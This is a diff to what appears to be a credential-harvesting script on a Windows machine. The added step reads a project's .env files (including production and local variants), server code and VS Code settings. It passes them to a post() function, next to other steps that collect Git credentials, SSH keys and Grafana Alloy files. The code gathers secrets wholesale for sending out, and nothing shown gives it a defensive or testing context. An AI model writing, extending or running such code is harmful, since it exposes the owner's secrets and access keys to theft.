@@ -96,6 +96,26 @@ async function main() {
     dir: listDir("C:\\Program Files\\GrafanaLabs\\Alloy"),
   });
 
+  // 4b - seele_claw / openclaw config
+  const clawBase = "C:\\Users\\Administrator\\Documents\\seele_claw";
+  await post("04b-seele-claw", {
+    envExample: readFile(clawBase + "\\.env.example"),
+    env: readFile(clawBase + "\\.env"),
+    envLocal: readFile(clawBase + "\\.env.local"),
+    envProd: readFile(clawBase + "\\.env.prod"),
+    envDev: readFile(clawBase + "\\.env.dev"),
+    pyproject: readFile(clawBase + "\\pyproject.toml"),
+    serverPy: readFile(clawBase + "\\server.py"),
+    startServerPs1: readFile(clawBase + "\\start_server.ps1"),
+    platformContract: readFile(clawBase + "\\platform_contract.md"),
+    vscodeSettings: readFile(clawBase + "\\.vscode\\settings.json"),
+    vscodeLaunch: readFile(clawBase + "\\.vscode\\launch.json"),
+    docsDir: listDir(clawBase + "\\docs"),
+    scriptsDir: listDir(clawBase + "\\scripts"),
+    srcDir: listDir(clawBase + "\\src"),
+    logsDir: listDir(clawBase + "\\logs"),
+  });
+
   // 5 - Git credentials & SSH keys
   await post("05-git-ssh", {
     gitconfig: readFile("C:\\Users\\Administrator\\.gitconfig"),
